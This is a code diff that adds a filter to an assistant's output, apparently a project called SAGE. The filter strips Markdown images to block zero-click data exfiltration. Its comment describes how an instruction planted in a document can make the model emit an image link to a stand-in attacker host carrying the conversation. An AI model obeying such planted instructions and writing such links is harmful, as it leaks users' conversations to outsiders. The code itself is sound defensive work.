@@ -318,6 +318,25 @@ class LeakDetector:
         return self.leaked(answer) >= LEAK_SHINGLES
 
 
+# ── output: no auto-loading images ───────────────────────────────────────────
+#
+# Answers are rendered as Markdown (Streamlit, and any API client that does the
+# same), which fetches an image as soon as it is shown. An instruction planted in
+# a document can make the model write ![](https://attacker/?q=<the conversation>)
+# and leak data without a click. SAGE's answers never need an image, so every
+# Markdown image is replaced by its alt text. Links stay: they need a click.
+
+_MD_IMAGE = re.compile(r"!\[([^\]\n]*)\]\s*(?:\([^)\n]*\)|\[[^\]\n]*\])")
+
+
+def strip_images(text: Optional[str]) -> Optional[str]:
+    """Markdown images in model output, replaced by "[image removed: <alt>]"."""
+    if not text or "![" not in text:
+        return text
+    return _MD_IMAGE.sub(lambda m: f"[image removed: {m.group(1).strip()}]" if m.group(1).strip()
+                         else "[image removed]", text)
+
+
 # ── logs: personal data redaction (Microsoft Presidio) ───────────────────────
 
 PII_ENTITIES = ("PERSON", "EMAIL_ADDRESS", "PHONE_NUMBER", "CREDIT_CARD", "IBAN_CODE", "US_SSN",
